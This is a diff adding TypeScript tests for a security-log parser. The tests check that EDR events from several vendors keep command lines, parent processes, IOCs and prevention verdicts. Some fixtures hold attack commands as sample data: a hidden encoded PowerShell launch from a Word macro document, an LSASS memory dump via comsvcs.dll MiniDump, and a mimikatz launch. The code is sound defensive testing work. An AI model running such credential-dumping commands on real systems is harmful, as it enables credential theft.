+  const ENC = "powershell.exe -nop -w hidden -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQA";
+
+  const mde = P({ Timestamp: "2026-08-03T10:00:00.0000000Z", DeviceId: "d1",
+    DeviceName: "fin-ws-014.corp.local", ActionType: "ProcessCreated", FileName: "powershell.exe",
+    SHA256: "a".repeat(64), ProcessCommandLine: ENC, AccountName: "jsmith", AccountDomain: "CORP",
+    InitiatingProcessFileName: "WINWORD.EXE",
+    InitiatingProcessCommandLine: '"WINWORD.EXE" /q "C:\\Users\\jsmith\\Downloads\\invoice.docm"' });
+  const cb = P({ type: "endpoint.event.procstart", device_name: "FIN-WS-014",
+    device_external_ip: "203.0.113.9", process_name: "powershell.exe",
+    process_cmdline: "powershell.exe -enc SQBFAFgA", process_username: "CORP\\jsmith",
+    parent_cmdline: "C:\\Program Files\\Microsoft Office\\WINWORD.EXE", parent_name: "winword.exe",
+    org_key: "ABC" });
+  const cx = P({ alert_id: "12345", severity: "high", name: "Suspicious PowerShell", category: "Execution",
+    endpoint_id: "e1", host_name: "FIN-WS-014",
+    actor_process_command_line: "powershell.exe -nop -enc SQBFAFgA",
+    actor_process_image_name: "powershell.exe", actor_process_image_sha256: "c".repeat(64),
+    user_name: "CORP\\jsmith", mitre_technique_id_and_name: ["T1059.001 - PowerShell"] });
+  for (const [n, r, needle] of [["defender", mde, "-EncodedCommand"], ["carbonblack", cb, "-enc"],
+                                ["cortex", cx, "-enc"]] as [string, any, string][]) {
+    if (!r) { bad.push(`${n}: not claimed`); continue; }
+    if (!r.fields?.commandLine) bad.push(`${n}: fields.commandLine is NULL — every LOLBin rule matches nothing`);
+    else if (!String(r.fields.commandLine).includes(needle)) bad.push(`${n}: wrong command line (${r.fields.commandLine})`);
+  }
+  // The ACTING process, never the initiating parent, must win the commandLine slot.
+  if (mde && /invoice\.docm/.test(String(mde.fields?.commandLine)))
+    bad.push("defender: the INITIATING parent's command line was stored as the event's command line");
+  if (mde && mde.fields?.parentProcess !== "WINWORD.EXE")
+    bad.push(`defender: the initiating parent is dropped (${mde.fields?.parentProcess})`);
+
+  const alert = P({ id: "da637869542298317950_-1234567890", incidentId: 99,
+    title: "Suspicious credential dumping activity", severity: "High", status: "New",
+    category: "CredentialAccess", detectionSource: "WindowsDefenderAtp",
+    computerDnsName: "fin-ws-014.corp.local", mitreTechniques: ["T1003.001"],
+    evidence: [{ entityType: "File", fileName: "rundll32.exe", sha256: "d".repeat(64) },
+               { entityType: "User", accountName: "jsmith", domainName: "CORP" }] });
+  if (!alert) bad.push("mde alert: not claimed");
+  else {
+    if (alert.hostname !== "fin-ws-014.corp.local")
+      bad.push(`mde alert: no device to isolate (hostname=${alert.hostname})`);
+    if (!alert.action) bad.push("mde alert: the alert status never reaches action");
+    if (!(alert.iocs || []).some((i: string) => /^sha256:d{64}$/.test(i)))
+      bad.push("mde alert: evidence[].sha256 never becomes an IOC — hash pivots miss it");
+  }
+
+  const cs = P({ metadata: { customerIDString: "cid", offset: 1, eventType: "DetectionSummaryEvent",
+      eventCreationTime: 1754216400000 },
+    event: { ProcessStartTime: 1754216390, ComputerName: "FIN-WS-014", UserName: "CORP\\jsmith",
+      DetectName: "Credential Theft via LSASS Memory Dump", Severity: 8, SeverityName: "Critical",
+      FileName: "rundll32.exe", CommandLine: "rundll32.exe comsvcs.dll, MiniDump 624 C:\\temp\\l.dmp full",
+      SHA256String: "e".repeat(64), LocalIP: "10.20.30.40",
+      PatternDispositionDescription: "Prevention, process killed.", PatternDispositionValue: 2048,
+      Tactic: "Credential Access", Technique: "OS Credential Dumping" } });
+  if (!cs) bad.push("crowdstrike: not claimed");
+  else {
+    if (!cs.action) bad.push("crowdstrike: no action — a prevention is indistinguishable from a detect-only alert");
+    if (!/Prevention, process killed/.test(String(cs.fields?.disposition)))
+      bad.push(`crowdstrike: the prevention verdict is dropped (${cs.fields?.disposition})`);
+    if (cs.fields?.mitreTactic !== "Credential Access" || !cs.fields?.mitreTechnique)
+      bad.push("crowdstrike: the ATT&CK mapping CrowdStrike already assigned is discarded");
+    // A name must never be filed where a rule expects an ID.
+    if (cs.fields?.mitreTechniqueId === "OS Credential Dumping")
+      bad.push("crowdstrike: a technique NAME was stored in the technique ID field");
+  }
+
+  const bt = P({ timestamp: "2026-08-03T12:00:00.000Z", policy_name: "Block Admin Tools",
+    status: "Denied", user: "CORP\\mallory", application: "mimikatz.exe", source_ip: "198.51.100.77" });
+  const btOk = P({ timestamp: "2026-08-03T12:01:00.000Z", policy_name: "Allow Dev Tools",
+    status: "Elevated", user: "CORP\\jsmith", application: "code.exe", source_ip: "10.0.0.5" });
+  if (!bt || !btOk) bad.push("beyondtrust: not claimed");
+  else {
+    if (bt.level === "info") bad.push("beyondtrust: a blocked privileged launch is level info — below every threshold");
+    if (!bt.action) bad.push("beyondtrust: a denied elevation has no action field");
+    if (bt.action === btOk.action) bad.push("beyondtrust: a denial and an elevation carry the same action");
+  }
+  // A record with no user must not be attributed to a synthetic "unknown" entity.
+  const btNoUser = P({ policy_name: "P", status: "Denied", application: "x.exe", source_ip: "10.0.0.9" });
+  if (btNoUser && btNoUser.user === "unknown")
+    bad.push("beyondtrust: a record with no user is attributed to the literal principal 'unknown'");
+
+  ok(bad.length === 0,
+    `EDR events keep the command line, the device and the verdict${bad.length ? " — " + bad.join("; ") : ""}`);
+  if (bad.length === 0) console.log("  ✓ defender / carbonblack / cortex / mde-alerts / crowdstrike / beyondtrust all complete");
+}
+
 // ── 1b. Numeric-field fuzz: a bad port value never yields a NaN/out-of-range port ──
 {
   console.log("\n=== numeric-field fuzz: no parser emits a NaN or out-of-range port ===");
